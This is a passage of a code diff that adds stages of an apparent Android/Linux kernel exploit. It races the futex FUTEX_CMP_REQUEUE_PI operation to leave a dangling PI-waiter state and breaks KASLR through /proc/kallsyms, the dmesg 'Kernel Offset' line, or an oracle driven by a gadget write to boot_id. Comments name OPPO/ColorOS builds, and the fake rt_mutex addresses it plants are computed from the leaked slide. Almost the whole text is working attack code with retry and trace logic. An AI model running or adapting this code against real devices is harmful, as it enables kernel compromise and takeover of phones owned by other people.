+  while (!atomic_load(&slide_waiter_waiting) ||
+         !atomic_load(&slide_owner_started)) {
+    usleep(1000);
+  }
+
+  usleep(20000);
+  errno = 0;
+  long rq_ret = futex_op(&slide_f_wait, FUTEX_CMP_REQUEUE_PI, 1, (void *)1,
+                         &slide_f_pi_target, 0);
+  /* -EDEADLK = the requeue's start_proxy_lock hit the pi cycle and
+   * remove_waiter() cleared the wrong task's pi_blocked_on = the dangle
+   * formed; -EAGAIN/-EINVAL = the waiter's timeout won the race and
+   * nothing dangles; 0/1 = requeue succeeded (no cycle seen). */
+  pr_info("slide child requeue ret=%ld errno=%d\n", rq_ret, errno);
+
+  /* Park until the waiter's stamp loop _exit()s the process (fallback
+   * timeout so a failed race does not hang the attempt forever). */
+  sleep(15);
+  pr_info("slide child: sleep 15 done - parking forever (no exit)\n");
+  for (;;) {
+    pause();
+  }
+}
+
+/* round-3: direct KASLR leak via /proc/kallsyms (safe; works when addresses
+ * are not restricted - common on OPPO/ColorOS debug builds) */
+static int slide_leak_from_kallsyms(void) {
+  FILE *f = fopen("/proc/kallsyms", "r");
+  if (!f) {
+    return 0;
+  }
+  char line[256];
+  uint64_t text = 0;
+  while (fgets(line, sizeof(line), f)) {
+    unsigned long long addr = 0;
+    char type = 0;
+    char name[128] = {0};
+    if (sscanf(line, "%llx %c %127s", &addr, &type, name) == 3 &&
+        strcmp(name, "_text") == 0) {
+      text = (uint64_t)addr;
+      break;
+    }
+  }
+  fclose(f);
+  if (text >= 0xffffff8000000000ULL && (text & 0xffff) == 0) {
+    kaslr_base = text;
+    kaslr_slide = kaslr_base - KIMAGE_TEXT_BASE;
+    kaslr_done = 1;
+    pr_success("slide-kallsyms-ok pid=%d base=%016llx slide=%016llx\n",
+               getpid(), (unsigned long long)kaslr_base,
+               (unsigned long long)kaslr_slide);
+    return 1;
+  }
+  pr_warning("slide: /proc/kallsyms restricted or _text unusable\n");
+  return 0;
+}
+
+/* round-3: dmesg "Kernel Offset" fallback */
+static int slide_leak_from_dmesg(void) {
+  FILE *f = popen("dmesg 2>/dev/null | grep 'Kernel Offset'", "r");
+  if (!f) {
+    return 0;
+  }
+  char line[256];
+  int got = 0;
+  unsigned long long off = 0;
+  while (fgets(line, sizeof(line), f)) {
+    if (sscanf(line, "%*[^:]Kernel Offset: 0x%llx", &off) == 1) {
+      got = 1;
+      break;
+    }
+  }
+  pclose(f);
+  if (!got) {
+    pr_warning("slide: dmesg Kernel Offset unavailable\n");
+    return 0;
+  }
+  kaslr_base = KIMAGE_TEXT_BASE + off;
+  kaslr_slide = kaslr_base - KIMAGE_TEXT_BASE;
+  kaslr_done = 1;
+  pr_success("slide-dmesg-ok pid=%d off=%016llx base=%016llx\n",
+             getpid(), off, (unsigned long long)kaslr_base);
+  return 1;
+}
+
+int slide_leak_kernel_base(void) {
+  if (slide_leak_from_kallsyms() || slide_leak_from_dmesg()) {
+    return 1;
+  }
+  const char *slide_env = getenv("GHOSTLOCK_SLIDE");
+  if (slide_env && *slide_env) {
+    slide_slide = strtoull(slide_env, NULL, 0);
+    pr_success("slide forced from GHOSTLOCK_SLIDE: slide=%016llx\n",
+               (unsigned long long)slide_slide);
+  } else {
+  slide_slide = slide_oracle_find_slide();
+  }
+  if (slide_slide == ~0ULL) {
+    /* No verified slide: every planted VA would be garbage and the first
+     * erase walk would panic. Fail the stage cleanly instead. */
+    pr_error("slide: oracle failed, refusing to run the race blind\n");
+    return 0;
+  }
+  kaslr_base = KIMAGE_TEXT_BASE + slide_slide;
+  kaslr_slide = slide_slide;
+  pr_success("slide oracle set kaslr_base=%016llx slide=%016llx\n",
+             (unsigned long long)kaslr_base,
+             (unsigned long long)kaslr_slide);
+#ifdef CFGOPS_4_19_STYLE
+  pr_warning("slide: bootid rb-gadget values derived for 4.19 "
+             "(READ_PAIR=%016llx RANDOM_BOOT_ID_DATA=%016llx)\n",
+             (unsigned long long)(SLIDE_READ_PAIR_IMAGE + slide_slide),
+             (unsigned long long)(SLIDE_RANDOM_BOOT_ID_DATA_IMAGE + slide_slide));
+#endif
+  for (int attempt = 1; attempt <= SLIDE_MAX_ATTEMPTS; attempt++) {
+#ifdef SLIDE_MIRROR_MODE
+    /* z3q: the walk only dereferences fake_lock as an all-zero empty
+     * rt_mutex, so the .bss tail hole (slid along with the image) stands
+     * in for the KernelSnitch-leaked payload page (see target.h). */
+    page_base = SLIDE_MIRROR_LOCK_IMAGE + slide_slide;
+    fake_lock = SLIDE_MIRROR_LOCK_IMAGE + slide_slide;
+    fake_w0 = fake_lock + 0x100; /* guard-only value in slide mode */
+    pr_info("slide mirror mode lock=%016zx\n", fake_lock);
+#else
+    page_base = prepare_good_kernel_page(PAGE_PAYLOAD_SLIDE);
+    if (!page_base || !fake_lock) {
+      continue;
+    }
+#endif
+
+    /* The gadget write lands during the CHILD's stamp window (the
+     * requeue-race cleanup erases the stamped rt_waiter). The boot_id
+     * readback happens HERE, in the parent, after the child is reaped. */
+    slide_capture_stock_bootid();
+
+    pid_t child = SYSCHK(fork());
+    if (child == 0) {
+      disable_rseq_for_thread();
+      log_slide_child_context();
+      slide_child_leak_stext();
+      pr_info("slide child: leak_stext returned, exiting\n");
+      _exit(1);
+    }
+
+    int status = 0;
+    int reaped = 0;
+    int early_stop = 0;
+    pr_info("slide parent: fork done child=%d\n", (int)child);
+    {
+      int tf = open("/data/local/tmp/slide_parent_trace.txt",
+                    O_WRONLY | O_CREAT | O_APPEND, 0666);
+      if (tf >= 0) {
+        dprintf(tf, "fork_done child=%d\n", (int)child);
+        close(tf);
+      }
+    }
+    for (int wt = 0; wt < 300; wt++) {
+      pid_t wr = waitpid(child, &status, WNOHANG);
+      if (wr == child) {
+        reaped = 1;
+        break;
+      }
+      if (wr < 0) {
+        break;
+      }
+      usleep(100000);
+      if ((wt % 10) == 9) {
+        int tf = open("/data/local/tmp/slide_parent_trace.txt",
+                      O_WRONLY | O_CREAT | O_APPEND, 0666);
+        if (tf >= 0) {
+          dprintf(tf, "wt=%d wr=%d\n", wt, (int)wr);
+          close(tf);
+        }
+      }
+      if ((wt % 10) == 9 && wt >= 40) {
+        if (slide_bootid_changed_now()) {
+          pr_info("slide parent: boot_id changed at wt=%d - proceeding (child parked)\n", wt);
+          early_stop = 1;
+          break;
+        }
+      }
+    }
+    {
+      int tf = open("/data/local/tmp/slide_parent_trace.txt",
+                    O_WRONLY | O_CREAT | O_APPEND, 0666);
+      if (tf >= 0) {
+        dprintf(tf, "wait_done reaped=%d status=%d\n", reaped, status);
+        close(tf);
+      }
+    }
+    pr_info("slide parent wait done reaped=%d status=%d\n", reaped, status);
+    if (!reaped) {
+      pr_warning("slide child not reaped after 30s - checking boot_id anyway\n");
+    }
+
+    uint64_t stext = slide_read_stext();
+    if (!stext) {
+      pr_warning("slide attempt %d failed (child status=%d, boot_id "
+                 "unchanged)\n", attempt, status);
+      continue;
+    }
+
+    kaslr_base = stext;
+    kaslr_slide = kaslr_base - KIMAGE_TEXT_BASE;
+    kaslr_done = 1;
+    pr_success("slide-kaslr-ok pid=%d base=%016llx slide=%016llx\n",
+               getpid(), (unsigned long long)kaslr_base,
+               (unsigned long long)kaslr_slide);
+    return 1;
+  }
+
+  return 0;
+}
